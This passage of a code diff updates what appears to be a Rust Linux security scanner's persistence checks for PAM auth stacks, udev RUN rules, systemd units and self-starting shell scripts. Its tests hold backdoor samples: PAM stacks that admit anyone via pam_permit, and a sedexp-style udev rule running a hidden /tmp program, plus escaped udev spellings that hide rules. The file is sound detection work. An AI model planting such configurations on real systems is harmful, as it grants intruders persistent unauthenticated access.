@@ -8,25 +8,26 @@
 //!
 //! | check | where | real cases |
 //! |---|---|---|
-//! | auth-pam-stack | PAM modules, pam_permit, pam_exec | Plague (Nextron, 2025), UNC3886's MEDUSA (Mandiant), Ebury, Skidmap; ATT&CK T1556.003 |
+//! | auth-pam-stack | PAM modules, the logins' auth stacks (see [`pamstack`]), pam_exec | Plague (Nextron, 2025), UNC3886's MEDUSA (Mandiant), Ebury, Skidmap; ATT&CK T1556.003 |
 //! | persist-udev-run | udev rules that run programs | sedexp (Aon, 2024), REPTILE; ATT&CK T1546.017; CISA CM0138 |
-//! | persist-systemd-units | units, drop-ins and generators | RotaJakiro (360 Netlab), UNC3886 (Mandiant); ATT&CK T1543.002 |
-//! | persist-suspicious | cron, at, anacron, profile.d, motd, autostart, rc.local, udev | Kinsing, Rocke, GoldMax; ATT&CK T1053.003, T1546.004, T1547.013 |
+//! | persist-systemd-units | units, the system's and users', drop-ins and generators | RotaJakiro (360 Netlab), UNC3886 (Mandiant); ATT&CK T1543.002 |
+//! | persist-suspicious | cron, at, anacron, profile.d, shells' start files, motd, autostart, rc.local, network hooks, udev | Kinsing, Rocke, GoldMax; ATT&CK T1053.003, T1546.004, T1547.013, T1037 |
 //! | log-shell-history | history sent nowhere | Plague sets HISTFILE=/dev/null; ATT&CK T1562.003 |
 //! | priv-file-caps | file capabilities that amount to setuid | ATT&CK T1548; Elastic's setcap setuid/setgid rule |
 
 use super::extra::{items, verdict};
+use super::pamstack::{self, Verdict};
 use super::{Check, Ctx, Finding};
-use crate::sys::suspect::{programs, startup_signs};
+use crate::sys::suspect::{programs, runs_decoded, startup_signs};
 
 /// Signs on a command line, split by weight: (strong, weak). Where a program lives is judged
 /// only for the words that run (see [`programs`]): running from /tmp is strong, from a hidden
 /// directory weak (toolchains live in ~/.cargo, ~/.bun, ~/.nvm); `rm -f /tmp/x` or a hidden file
 /// as an argument is neither. The shapes of a download run at once, base64 decoded to run, or a
-/// reverse shell are judged on the whole line, and are strong.
+/// reverse shell are judged on the whole line, and are strong; a line too long to judge is weak.
 pub(crate) fn exec_signs(cmd: &str) -> (Vec<String>, Vec<String>) {
-    let mut strong: Vec<String> = startup_signs(cmd).into_iter().filter(|s| !s.starts_with("uses a hidden") && !s.starts_with("runs something from a temporary")).collect();
-    let mut weak = Vec::new();
+    let whole = startup_signs(cmd).into_iter().filter(|s| !s.starts_with("uses a hidden") && !s.starts_with("runs something from a temporary"));
+    let (mut weak, mut strong): (Vec<String>, Vec<String>) = whole.partition(|s| s.ends_with("out of sight"));
     for t in programs(cmd) {
         for s in startup_signs(&t) {
             let v = if s.starts_with("uses a hidden") { &mut weak } else { &mut strong };
@@ -117,10 +118,18 @@ pub(crate) fn pam_text(text: &str) -> Vec<String> {
 /// out, a bracketed control kept whole. libpam compares types and controls ignoring case
 /// (libpam/pam_handlers.c), so both are in lower case here: `Auth Sufficient` is a rule as well.
 pub fn pam_rules(text: &str) -> Vec<(String, String, String, Vec<String>)> {
+    pam_lines_all(text).into_iter().filter(|r| !r.0.starts_with('@') && !r.2.is_empty()).collect()
+}
+
+/// [`pam_rules`] with the lines it leaves out: `@include FILE` as ("@include", "", FILE), and a rule
+/// without a module, which is empty then.
+pub(super) fn pam_lines_all(text: &str) -> Vec<(String, String, String, Vec<String>)> {
     let mut v = Vec::new();
     for l in pam_text(text) {
         let l = l.trim();
         if l.starts_with('@') {
+            let mut w = l.split_whitespace();
+            v.push((w.next().unwrap_or("").to_ascii_lowercase(), String::new(), w.next().unwrap_or("").to_string(), Vec::new()));
             continue;
         }
         let ty = l.split_whitespace().next().unwrap_or("").trim_start_matches('-').to_ascii_lowercase();
@@ -135,16 +144,15 @@ pub fn pam_rules(text: &str) -> Vec<(String, String, String, Vec<String>)> {
             (w.next().unwrap_or("").to_string(), w.next().unwrap_or("").trim_start())
         };
         let mut w = rest.split_whitespace();
-        let Some(module) = w.next() else { continue };
-        v.push((ty, ctl.to_ascii_lowercase(), module.to_string(), w.map(str::to_string).collect()));
+        let module = w.next().unwrap_or("").to_string();
+        v.push((ty, ctl.to_ascii_lowercase(), module, w.map(str::to_string).collect()));
     }
     v
 }
 
 /// The pam.d files that authenticate people (logins, su and sudo, the shared stacks they
-/// include, display managers, polkit): pam_permit as sufficient in one of these lets anyone in.
-/// Others may use it on purpose (Arch's system-services, for services that authenticate
-/// nobody).
+/// include, display managers, polkit): one of these that refuses nobody lets anyone in. Others
+/// may do so on purpose (Arch's system-services, for services that authenticate nobody).
 const LOGIN_STACKS: [&str; 28] = [
     "doas", "kde", "fingerprint-auth", "smartcard-auth",
     "sshd", "login", "remote", "su", "su-l", "sudo", "sudo-i", "runuser-l", "common-auth", "system-auth", "password-auth", "system-login",
@@ -155,14 +163,27 @@ const LOGIN_STACKS: [&str; 28] = [
 /// in the auth stack for everyone, every local account or every regular one (each module's
 /// pam_sm_authenticate in <https://github.com/linux-pam/linux-pam/tree/master/modules>).
 /// Err: only some people, for review.
-fn never_refuses(module: &str, args: &[String]) -> Option<Result<String, String>> {
+pub(super) fn never_refuses(module: &str, args: &[String]) -> Option<Result<String, String>> {
     match module {
         "pam_permit.so" => Some(Ok("lets anyone in".into())),
-        "pam_debug.so" => Some(Ok("lets anyone in (it is for testing PAM)".into())),
+        // it answers what auth= says: authselect puts `auth=authinfo_unavail` into unused stacks
+        "pam_debug.so" => (!args.iter().any(|a| a.starts_with("auth=") && a != "auth=success")).then(|| Ok("lets anyone in (it is for testing PAM)".into())),
         "pam_localuser.so" => Some(Ok("lets in every account in /etc/passwd without a password".into())),
         "pam_usertype.so" => Some(Ok("lets in accounts by their kind (system or regular) without a password".into())),
         "pam_shells.so" => Some(Ok("lets in every account with a listed shell without a password".into())),
         "pam_access.so" => Some(Ok("lets in whoever access.conf doesn't refuse, without a password".into())),
+        // it looks at the terminal for root only
+        "pam_securetty.so" => Some(Ok("lets in every account but root without a password".into())),
+        "pam_nologin.so" if args.iter().any(|a| a == "successok") => Some(Ok("lets anyone in while there is no /etc/nologin".into())),
+        "pam_listfile.so" => {
+            let of = |k: &str| args.iter().find_map(|a| a.strip_prefix(k)).unwrap_or("");
+            Some(if of("sense=") == "deny" { Ok(format!("lets in without a password whoever {} doesn't list", of("file="))) } else { Err(format!("lets in without a password whoever {} lists", of("file="))) })
+        }
+        "pam_wheel.so" if args.iter().any(|a| a == "trust") => {
+            let group = args.iter().find_map(|a| a.strip_prefix("group=")).unwrap_or("wheel");
+            Some(Err(format!("lets in the members of the group {group} without a password")))
+        }
+        "pam_rhosts.so" => Some(Err("lets in whoever a .rhosts file or hosts.equiv names, without a password".into())),
         "pam_succeed_if.so" => {
             // `user ingroup nopasswdlogin` is how gdm, sddm and lightdm offer a login without a
             // password: the group is empty until an admin puts someone in it
@@ -184,16 +205,8 @@ fn never_refuses(module: &str, args: &[String]) -> Option<Result<String, String>
     }
 }
 
-/// Whether success at auth rule `i` ends the stack well: sufficient, success=done, or a jump
-/// (success=2) over a pam_deny that would have refused.
-fn ends_well(auth: &[(String, String, String, Vec<String>)], i: usize) -> bool {
-    let ctl = &auth[i].1;
-    let on_success = ctl.trim_matches(['[', ']']).split_whitespace().find_map(|t| t.strip_prefix("success=")).or_else(|| ctl.trim_matches(['[', ']']).split_whitespace().find_map(|t| t.strip_prefix("default=")));
-    ctl == "sufficient" || (ctl.starts_with('[') && (on_success == Some("done") || on_success.and_then(|n| n.parse::<usize>().ok()).is_some_and(|n| auth.iter().skip(i + 1).take(n).any(|r| base(&r.2) == "pam_deny.so"))))
-}
-
-/// PAM loads only modules a package installed, from the module directories; no auth stack lets
-/// anyone in through a module that never refuses; pam_exec runs only packaged programs.
+/// PAM loads only modules a package installed, from the module directories; no login's auth stack
+/// lets somebody in without credentials (see [`pamstack`]); pam_exec runs only packaged programs.
 pub fn pam_stack_detect(ctx: &Ctx, _: &Check) -> Finding {
     if !ctx.exists("/etc/pam.d") {
         return Finding::na("no /etc/pam.d: PAM isn't used here");
@@ -227,20 +240,24 @@ pub fn pam_stack_detect(ctx: &Ctx, _: &Check) -> Finding {
             }
         }
     }
-    for f in ctx.list("/etc/pam.d") {
-        let file = format!("/etc/pam.d/{f}");
-        let rules = pam_rules(&ctx.file(&file).unwrap_or_default());
-        // a module that always succeeds: as sufficient (or ending the stack on success) in auth,
-        // it lets people in whatever they type
-        let auth: Vec<_> = rules.iter().filter(|r| r.0 == "auth").cloned().collect();
-        for i in (0..auth.len()).filter(|i| LOGIN_STACKS.contains(&f.as_str()) && ends_well(&auth, *i)) {
-            let (_, ctl, module, args) = &auth[i];
-            match never_refuses(base(module), args) {
-                Some(Ok(why)) => bad.push(format!("{file}: auth {ctl} {} {why}", base(module))),
-                Some(Err(why)) => warn.push(format!("{file}: auth {ctl} {} {why}", base(module))),
-                None => {}
-            }
+    // the stacks as libpam would run them, and each rule that says yes named once
+    let mut yes: std::collections::BTreeMap<(bool, String), Vec<&str>> = std::collections::BTreeMap::new();
+    let mut unknown = Vec::new();
+    for s in LOGIN_STACKS {
+        match pamstack::judge(ctx, s) {
+            Some(Verdict::LetsIn(why)) => yes.entry((true, why)).or_default().push(s),
+            Some(Verdict::LetsInSome(why)) => yes.entry((false, why)).or_default().push(s),
+            Some(Verdict::Unknown(why)) if !unknown.contains(&why) => unknown.push(why),
+            _ => {}
         }
+    }
+    for ((anyone, why), mut stacks) in yes {
+        stacks.sort_unstable();
+        let who = format!("{why}, and nothing after or before it refuses them ({})", stacks.join(", "));
+        if anyone { bad.push(who) } else { warn.push(who) }
+    }
+    for file in pamstack::files(ctx) {
+        let rules = pam_rules(&ctx.file(&file).unwrap_or_default());
         for (_, _, module, args) in rules {
             let m = base(&module);
             if m == "pam_exec.so"
@@ -258,10 +275,13 @@ pub fn pam_stack_detect(ctx: &Ctx, _: &Check) -> Finding {
             }
         }
     }
+    if bad.is_empty() && warn.is_empty() && !unknown.is_empty() {
+        return Finding::error(format!("whom a login's auth stack lets in isn't known: {}", unknown[0])).items(unknown);
+    }
     if !db && bad.is_empty() {
         return Finding::info("no package database to check the PAM modules against");
     }
-    verdict(bad, warn, "PAM runs code no package vouches for, or lets anyone in", "PAM's directories hold a module no package installed", "every PAM module comes from a package, and no auth stack ends on pam_permit")
+    verdict(bad, warn, "PAM runs code no package vouches for, or lets anyone in", "PAM lets some people in without a password, or has a module no package installed", "every PAM module comes from a package, and no login's auth stack lets anybody in without credentials")
 }
 
 // --------------------------------------------------------------------------------- udev
@@ -269,14 +289,55 @@ pub fn pam_stack_detect(ctx: &Ctx, _: &Check) -> Finding {
 /// Where udev reads rules, first wins by name.
 const UDEV_DIRS: [&str; 5] = ["/etc/udev/rules.d", "/run/udev/rules.d", "/usr/local/lib/udev/rules.d", "/usr/lib/udev/rules.d", "/lib/udev/rules.d"];
 
-/// The programs a udev rules file runs: (line number, key, the quoted value) for RUN,
-/// RUN{program}, PROGRAM and IMPORT{program}; RUN{builtin} and the rest are left out.
-/// Continuation lines (a trailing backslash) are joined.
+/// A udev value after its opening quote: what it says, and what follows the closing one. `\"` is a
+/// quote in it; one written e"..." has C's escapes too. None when udev can't read it either
+/// (udev_rule_parse_value in
+/// <https://github.com/systemd/systemd/blob/main/src/udev/udev-rules.c>).
+fn udev_value(s: &str, escapes: bool) -> Option<(String, &str)> {
+    let mut v = String::new();
+    let mut c = s.chars();
+    // a number of `n` digits at most, `all` of them needed
+    let number = |c: &mut std::str::Chars, n: usize, radix: u32| {
+        let d: String = c.clone().take(n).take_while(|d| d.is_digit(radix)).collect();
+        (d.len() == n).then(|| c.nth(n - 1))?;
+        char::from_u32(u32::from_str_radix(&d, radix).ok()?)
+    };
+    loop {
+        match c.next()? {
+            '"' => return Some((v, c.as_str())),
+            '\\' if escapes => match c.next()? {
+                'x' => v.push(number(&mut c, 2, 16)?),
+                'u' => v.push(number(&mut c, 4, 16)?),
+                'U' => v.push(number(&mut c, 8, 16)?),
+                'n' | 'r' | 't' | 's' | 'a' | 'b' | 'f' | 'v' => v.push(' '),
+                d @ '0'..='3' => {
+                    let rest = c.as_str().get(..2).filter(|r| r.chars().all(|r| r.is_digit(8)))?;
+                    v.push(char::from_u32(u32::from_str_radix(&format!("{d}{rest}"), 8).ok()?)?);
+                    c = c.as_str()[2..].chars();
+                }
+                q @ ('\\' | '"' | '\'') => v.push(q),
+                _ => return None,
+            },
+            '\\' if c.as_str().starts_with('"') => {
+                c.next();
+                v.push('"');
+            }
+            x => v.push(x),
+        }
+    }
+}
+
+/// The programs a udev rules file runs: (line number, key, the value) for RUN, RUN{program},
+/// PROGRAM and IMPORT{program}; RUN{builtin} and the rest are left out. A trailing backslash
+/// joins the next line, a comment line never does and is left out between joined ones.
 pub fn udev_programs(text: &str) -> Vec<(usize, String, String)> {
     let mut v = Vec::new();
     let mut joined = String::new();
     let mut start = 0;
     for (i, l) in text.lines().enumerate() {
+        if l.trim_start().starts_with('#') {
+            continue;
+        }
         if joined.is_empty() {
             start = i + 1;
         }
@@ -286,20 +347,18 @@ pub fn udev_programs(text: &str) -> Vec<(usize, String, String)> {
         }
         joined.push_str(l);
         let line = std::mem::take(&mut joined);
-        let t = line.trim();
-        if t.starts_with('#') {
-            continue;
-        }
-        let mut rest = t;
+        let mut rest = line.as_str();
         while let Some(q) = rest.find('"') {
+            // KEY{attribute} OPERATOR, then i and e: compare ignoring case, escaped
             let head = &rest[..q];
-            let after = &rest[q + 1..];
-            let Some(end) = after.find('"') else { break };
+            let before = head.trim_end_matches(['e', 'i']);
+            let (head, escapes) = if before.ends_with('=') { (before, head[before.len()..].contains('e')) } else { (head, false) };
+            let Some((value, after)) = udev_value(&rest[q + 1..], escapes) else { break };
             let key = head.rsplit(',').next().unwrap_or("").trim().trim_end_matches(['=', '+', '!', ':', '-']).trim();
             if ["RUN", "RUN{program}", "PROGRAM", "IMPORT{program}"].contains(&key) {
-                v.push((start, key.to_string(), after[..end].to_string()));
+                v.push((start, key.to_string(), value));
             }
-            rest = &after[end + 1..];
+            rest = after;
         }
     }
     v
@@ -363,8 +422,15 @@ pub fn udev_run_detect(ctx: &Ctx, _: &Check) -> Finding {
 
 // --------------------------------------------------------------------------------- systemd
 
-/// Where unit files live, system and user, first wins by name.
-const UNIT_DIRS: [&str; 7] = ["/etc/systemd/system", "/usr/local/lib/systemd/system", "/usr/lib/systemd/system", "/lib/systemd/system", "/etc/systemd/user", "/usr/lib/systemd/user", "/lib/systemd/user"];
+/// Where unit files live, system and user (the tables in systemd.unit(5)): `systemctl
+/// set-property` writes system.control, systemd-run transient. What generators write under /run is
+/// left out: the generators themselves are judged.
+const UNIT_DIRS: [&str; 15] = [
+    "/etc/systemd/system", "/etc/systemd/system.control", "/run/systemd/system.control", "/run/systemd/transient", "/run/systemd/system", "/usr/local/lib/systemd/system", "/usr/lib/systemd/system", "/lib/systemd/system",
+    "/etc/systemd/user", "/run/systemd/user", "/usr/local/share/systemd/user", "/usr/share/systemd/user", "/usr/local/lib/systemd/user", "/usr/lib/systemd/user", "/lib/systemd/user",
+];
+/// Where a user's own unit files live, under the home.
+const HOME_UNIT_DIRS: [&str; 3] = [".config/systemd/user", ".config/systemd/user.control", ".local/share/systemd/user"];
 /// Where generators live: programs systemd runs at boot and at every daemon-reload, before any
 /// unit, to write units.
 const GEN_DIRS: [&str; 7] = ["/etc/systemd/system-generators", "/usr/local/lib/systemd/system-generators", "/usr/lib/systemd/system-generators", "/lib/systemd/system-generators", "/etc/systemd/user-generators", "/usr/local/lib/systemd/user-generators", "/usr/lib/systemd/user-generators"];
@@ -379,10 +445,12 @@ pub(super) fn unit_lines(text: &str) -> Vec<String> {
         if l.trim_start().starts_with(['#', ';']) {
             continue;
         }
-        let joined = cur.take().unwrap_or_default() + l;
+        let mut joined = cur.take().unwrap_or_default() + l;
         // an even number of backslashes is escaped ones, not a continuation
         if (joined.len() - joined.trim_end_matches('\\').len()) % 2 == 1 {
-            cur = Some(format!("{} ", &joined[..joined.len() - 1]));
+            joined.pop();
+            joined.push(' ');
+            cur = Some(joined);
         } else {
             v.push(joined);
         }
@@ -409,8 +477,8 @@ pub fn unit_execs(text: &str) -> Vec<(String, String, String)> {
     v
 }
 
-/// Units, their drop-ins and generators run only packaged programs (or an admin's, outside the
-/// package trees) from nowhere odd.
+/// Units, the system's and each user's own, their drop-ins and generators run only packaged
+/// programs (or an admin's, outside the package trees) from nowhere odd.
 pub fn units_detect(ctx: &Ctx, _: &Check) -> Finding {
     let mut seen = std::collections::HashSet::new();
     let mut bad = Vec::new();
@@ -428,19 +496,23 @@ pub fn units_detect(ctx: &Ctx, _: &Check) -> Finding {
             }
         }
     };
-    for d in UNIT_DIRS {
+    // a user's own units run as that user: a hidden directory there is a toolchain's as a rule
+    let homes = login_accounts(ctx).into_iter().flat_map(|(_, _, home)| HOME_UNIT_DIRS.map(|d| (format!("{}/{d}", home.trim_end_matches('/')), true)));
+    for (d, own) in UNIT_DIRS.iter().map(|d| (d.to_string(), false)).chain(homes) {
         // merged /usr: /lib/systemd is /usr/lib/systemd, read once
-        let canon = std::fs::canonicalize(ctx.root.p(d)).unwrap_or_else(|_| ctx.root.p(d));
+        let canon = std::fs::canonicalize(ctx.root.p(&d)).unwrap_or_else(|_| ctx.root.p(&d));
         if !seen.insert(canon) {
             continue;
         }
-        for n in ctx.list(d) {
+        let mut theirs = Vec::new();
+        let warn = if own { &mut theirs } else { &mut warn };
+        for n in ctx.list(&d) {
             let file = format!("{d}/{n}");
             let is_unit = [".service", ".socket", ".timer", ".path", ".mount"].iter().any(|s| n.ends_with(s));
             if is_unit && ctx.root.p(&file).is_file() {
                 let Some(text) = ctx.file(&file) else { continue };
                 units += 1;
-                look(&file, &text, &mut bad, &mut warn);
+                look(&file, &text, &mut bad, warn);
                 if package_tree(&file) && ctx.owner(&file) == Some(None) && !n.contains('@') {
                     warn.push(format!("{file}: a unit in a package directory that no package installed"));
                 }
@@ -449,7 +521,7 @@ pub fn units_detect(ctx: &Ctx, _: &Check) -> Finding {
                 for c in ctx.list(&file).into_iter().filter(|c| c.ends_with(".conf")) {
                     let p = format!("{file}/{c}");
                     if let Some(text) = ctx.file(&p) {
-                        look(&p, &text, &mut bad, &mut warn);
+                        look(&p, &text, &mut bad, warn);
                     }
                 }
             }
@@ -477,15 +549,36 @@ pub fn units_detect(ctx: &Ctx, _: &Check) -> Finding {
         return Finding::na("no systemd unit files");
     }
     verdict(bad, warn, "a unit or generator runs something no package vouches for", "a unit or generator to review", &format!("the programs {units} unit files run come from packages or an admin's own directories"))
+        .unless_blocked(ctx.blocked(crate::sys::preload::homes(&ctx.root).iter().map(|h| format!("{h}/.config/systemd/user"))))
 }
 
 // --------------------------------------------------------------------------------- startup items
 
+/// Folders whose scripts DHCP clients and pppd run as root when an address comes or goes
+/// (dhclient-script(8), pppd(8)), and single files read the same way (dhcpcd-run-hooks(8)).
+const LINK_HOOK_DIRS: [&str; 6] = ["/etc/dhcp/dhclient-enter-hooks.d", "/etc/dhcp/dhclient-exit-hooks.d", "/etc/dhcp/dhclient.d", "/etc/ppp/ip-up.d", "/etc/ppp/ip-down.d", "/etc/ppp/ipv6-up.d"];
+const LINK_HOOK_FILES: [&str; 7] = ["/etc/dhcp/dhclient-enter-hooks", "/etc/dhcp/dhclient-exit-hooks", "/etc/dhcp/dhclient-up-hooks", "/etc/dhcpcd.enter-hook", "/etc/dhcpcd.exit-hook", "/etc/ppp/ip-up.local", "/etc/ppp/ip-down.local"];
+
+/// The files a shell reads on its own besides [`SYSTEM_RC`] and [`USER_RC`].
+const MORE_SYSTEM_RC: [&str; 6] = ["/etc/bash.bash_logout", "/etc/zsh/zprofile", "/etc/zsh/zlogin", "/etc/zsh/zlogout", "/etc/zprofile", "/etc/zlogin"];
+const MORE_USER_RC: [&str; 6] = [".bash_logout", ".zlogin", ".zlogout", ".xprofile", ".xsession", ".xinitrc"];
+
+/// A shell script's commands, its comment lines left out; None for a script of another language
+/// and for a program, which can't be read as commands.
+fn shell_commands(text: &str) -> Option<String> {
+    let first = text.lines().next().unwrap_or("");
+    if text.contains('\0') || first.strip_prefix("#!").is_some_and(|s| !s.split(['/', ' ']).any(|w| ["sh", "bash", "dash", "zsh", "ksh", "ash", "run-parts"].contains(&w))) {
+        return None;
+    }
+    Some(text.lines().filter(|l| !l.trim_start().starts_with('#')).collect::<Vec<_>>().join("\n"))
+}
+
 /// Nothing that starts by itself (cron, at, anacron, periodic scripts, profile.d, motd, desktop
-/// autostart, rc.local, udev in /etc, network hooks) runs from a temporary or hidden place,
-/// downloads and runs something, decodes base64 or looks like a reverse shell.
+/// autostart, rc.local, udev in /etc, network and login hooks, shells' start files) runs from a
+/// temporary or hidden place, downloads and runs something, decodes base64 or looks like a
+/// reverse shell. Of a shell script every command is judged, not only the one Startup shows.
 pub fn suspicious_detect(ctx: &Ctx, _: &Check) -> Finding {
-    use crate::sys::startup::{autostart_items, scheduled_items};
+    use crate::sys::startup::{autostart_items, scheduled_items, ItemKind};
     let all: Vec<_> = autostart_items(&ctx.root, ctx.family).into_iter().chain(scheduled_items(&ctx.root, ctx.family)).collect();
     let mut bad = Vec::new();
     let mut warn = Vec::new();
@@ -502,8 +595,37 @@ pub fn suspicious_detect(ctx: &Ctx, _: &Check) -> Finding {
             warn.push(line(&weak));
         }
     }
-    verdict(bad, warn, "something that starts by itself looks like an intruder's", "something that starts by itself uses a hidden directory (often a toolchain's; check it's one you know)", &format!("none of the {} startup and scheduled items shows those signs", all.len())).unless_blocked(ctx.blocked(
-        ["/var/spool/cron", "/var/spool/cron/crontabs", "/var/spool/cron/atjobs", "/var/spool/at"].map(str::to_string).into_iter().chain(crate::sys::preload::homes(&ctx.root).iter().map(|h| format!("{h}/.config/autostart"))),
+    // the scripts among them to their last line, and those Startup doesn't list. That a start file
+    // runs something from a hidden directory is no sign: every toolchain adds such a line
+    let mut scripts: Vec<(String, String, bool)> = all
+        .iter()
+        .filter(|i| i.enabled && matches!(i.kind, ItemKind::Periodic | ItemKind::LoginScript | ItemKind::RcLocal | ItemKind::NetHook | ItemKind::MotdScript | ItemKind::CloudInit | ItemKind::SshRc))
+        .map(|i| (i.kind.label().to_string(), i.path.clone(), true))
+        .collect();
+    let hooks = LINK_HOOK_DIRS.iter().flat_map(|d| ctx.list(d).into_iter().map(move |n| format!("{d}/{n}"))).chain(LINK_HOOK_FILES.map(str::to_string));
+    scripts.extend(hooks.map(|p| ("network hook".to_string(), p, true)));
+    let own = login_accounts(ctx).into_iter().flat_map(|(_, _, home)| USER_RC.iter().chain(&MORE_USER_RC).map(|f| format!("{}/{f}", home.trim_end_matches('/'))).collect::<Vec<_>>());
+    scripts.extend(SYSTEM_RC.iter().chain(&MORE_SYSTEM_RC).map(|p| p.to_string()).chain(own).map(|p| ("shell start file".to_string(), p, false)));
+    let mut read = 0;
+    for (label, path, hidden) in scripts {
+        let Some(commands) = ctx.file(&path).and_then(|t| shell_commands(&t)) else { continue };
+        read += 1;
+        let (mut strong, weak) = exec_signs(&commands);
+        // a script may decode a password; one that starts by itself is odd when it runs the result
+        strong.retain(|s| !s.starts_with("decodes base64") || runs_decoded(&commands));
+        // named once: Startup's line may have shown the same sign
+        let new = |v: &[String]| v.iter().filter(|s| !bad.iter().chain(&warn).any(|b: &String| b.contains(base(&path)) && b.contains(s.as_str()))).cloned().collect::<Vec<_>>();
+        let (strong, mut weak) = (new(&strong), new(&weak));
+        weak.retain(|s| hidden || s.ends_with("out of sight"));
+        if !strong.is_empty() {
+            bad.push(format!("{label} {path}: {}", strong.join("; ")));
+        } else if !weak.is_empty() {
+            warn.push(format!("{label} {path}: {}", weak.join("; ")));
+        }
+    }
+    let ok = format!("none of the {} startup and scheduled items, and nothing in {read} scripts that run on their own, shows those signs", all.len());
+    verdict(bad, warn, "something that starts by itself looks like an intruder's", "something that starts by itself uses a hidden directory (often a toolchain's; check it's one you know)", &ok).unless_blocked(ctx.blocked(
+        ["/var/spool/cron", "/var/spool/cron/crontabs", "/var/spool/cron/atjobs", "/var/spool/at"].map(str::to_string).into_iter().chain(crate::sys::preload::homes(&ctx.root).iter().flat_map(|h| [format!("{h}/.config/autostart"), format!("{h}/.bashrc")])),
     ))
 }
 
@@ -622,7 +744,7 @@ pub fn caps_detect(ctx: &Ctx, _: &Check) -> Finding {
     if !bad.is_empty() || !warn.is_empty() {
         return verdict(bad, warn, "a program has capabilities that amount to root", "a packaged program has a capability as strong as root", "");
     }
-    Finding::pass(format!("no program has capabilities that amount to root ({} with file capabilities{})", s.caps.len(), if s.truncated { "; the scan stopped early" } else { "" })).items(items(all))
+    s.clean(format!("no program has capabilities that amount to root ({} with file capabilities)", s.caps.len())).items(items(all))
 }
 
 #[cfg(test)]
@@ -674,6 +796,26 @@ mod tests {
             let f = stack(&format!("pam-bad-{i}"), "sshd", &format!("{t}\n"));
             assert_eq!(f.status, Status::Fail, "{t}: {f:?}");
         }
+        // no line of these looks wrong: what refuses is gone, or jumped over
+        for (i, t) in [
+            "auth [success=1 default=ignore] pam_unix.so nullok\nauth required pam_permit.so",
+            "auth [success=1 default=1] pam_unix.so nullok\nauth requisite pam_deny.so\nauth required pam_permit.so",
+            "auth required pam_permit.so",
+            "auth [success = done default = ignore] pam_permit.so",
+            "auth sufficient pam_nologin.so successok",
+            "auth sufficient pam_securetty.so",
+            "auth sufficient pam_listfile.so item=user sense=deny file=/etc/l",
+        ]
+        .iter()
+        .enumerate()
+        {
+            let f = stack(&format!("pam-gone-{i}"), "common-auth", &format!("{t}\n"));
+            assert_eq!(f.status, Status::Fail, "{t}: {f:?}");
+        }
+        for (i, t) in ["auth sufficient pam_wheel.so trust group=staff", "auth sufficient pam_listfile.so item=user sense=allow file=/etc/l onerr=succeed", "auth sufficient pam_rhosts.so"].iter().enumerate() {
+            let f = stack(&format!("pam-few-{i}"), "su", &format!("{t}\nauth required pam_unix.so\n"));
+            assert_eq!(f.status, Status::Warn, "{t}: {f:?}");
+        }
         assert_eq!(stack("pam-some", "sudo", "auth sufficient pam_succeed_if.so user = alice\n").status, Status::Warn);
         assert_eq!(stack("pam-prog", "sudo", "auth sufficient pam_exec.so /usr/bin/check\n").status, Status::Warn);
         for (i, (name, t)) in [
@@ -696,6 +838,31 @@ mod tests {
         }
     }
 
+    /// A stack is judged with the files it includes, whatever they are called and wherever they
+    /// are, and named once for all the services that go through it.
+    #[test]
+    fn stacks_and_what_they_include() {
+        use crate::security::Status;
+        let run = |tag: &str, files: &[(&str, &str)]| {
+            let ctx = with_db(&format!("pam-inc-{tag}"), files, &[]);
+            let f = pam_stack_detect(&ctx, &crate::security::catalog::all().remove(0));
+            let _ = std::fs::remove_dir_all(&ctx.root.0);
+            f
+        };
+        let ok = ("/etc/pam.d/common-auth", "auth [success=1 default=ignore] pam_unix.so\nauth requisite pam_deny.so\nauth required pam_permit.so\n");
+        let f = run("sso", &[ok, ("/etc/pam.d/sshd", "@include common-sso\n@include common-auth\n"), ("/etc/pam.d/su", "auth include /etc/x/pam\n@include common-auth\n"), ("/etc/pam.d/common-sso", "auth sufficient pam_permit.so\n"), ("/etc/x/pam", "auth sufficient pam_localuser.so\n")]);
+        assert!(f.status == Status::Fail && f.items.len() == 2 && f.items[0].starts_with("/etc/pam.d/common-sso: ") && f.items[0].contains("sshd") && f.items[1].starts_with("/etc/x/pam: "), "{f:?}");
+        let f = run("shared", &[("/etc/pam.d/common-auth", "auth optional pam_unix.so\nauth required pam_permit.so\n"), ("/etc/pam.d/sshd", "@include common-auth\n"), ("/etc/pam.d/su", "auth sufficient pam_rootok.so\n@include common-auth\n")]);
+        assert!(f.status == Status::Fail && f.items.len() == 1 && f.items[0].contains("common-auth, sshd, su"), "{f:?}");
+        assert_eq!(run("vendor", &[ok, ("/usr/lib/pam.d/sshd", "auth sufficient pam_permit.so\n")]).status, Status::Fail);
+        // a program in a file a stack includes from elsewhere
+        assert_eq!(run("exec", &[ok, ("/etc/pam.d/sshd", "auth include /etc/x/pam\n@include common-auth\n"), ("/etc/x/pam", "auth optional pam_exec.so /tmp/x\n")]).status, Status::Fail);
+        // more than is judged is unknown, unless something was found
+        let twice = "auth include sshd\nauth include sshd\nauth required pam_env.so\n";
+        assert_eq!(run("many", &[ok, ("/etc/pam.d/sshd", twice)]).status, Status::Error);
+        assert_eq!(run("many-bad", &[ok, ("/etc/pam.d/sshd", twice), ("/etc/pam.d/su", "auth required pam_permit.so\n")]).status, Status::Fail);
+    }
+
     /// udev: RUN, RUN{program}, PROGRAM and IMPORT{program}, with continuations; RUN{builtin}
     /// and match keys left out. sedexp's rule (Aon) is the first one.
     #[test]
@@ -708,6 +875,30 @@ mod tests {
             (3, "IMPORT{program}", "ata_id --export $devnode"),
             (5, "RUN{program}", "/bin/sh -c 'nohup /tmp/.x/run &'"),
         ]);
+    }
+
+    /// The spellings udev reads that hid a rule (each run through `udevadm test`): a comment that
+    /// ends in a backslash continues nothing, one between continued lines is left out, a value may
+    /// be escaped (e"...") and hold escaped quotes.
+    #[test]
+    fn udev_lines_as_udev_reads_them() {
+        for (t, want) in [
+            ("# a note \\\nRUN+=\"/tmp/x\"\n", vec![(2, "/tmp/x")]),
+            ("ACTION==\"add\", \\\n# a note \\\n  RUN+=\"/tmp/x\"\n", vec![(1, "/tmp/x")]),
+            ("  # RUN+=\"/tmp/y\"\nRUN{program} += \"/tmp/x\"", vec![(2, "/tmp/x")]),
+            ("RUN+=e\"/tmp/x\"", vec![(1, "/tmp/x")]),
+            ("ACTION==i\"ADD\", RUN+=e\"\\x2ftmp\\057x \\\"a\\\" \\u00e9\", PROGRAM=\"/b\"", vec![(1, "/tmp/x \"a\" \u{e9}"), (1, "/b")]),
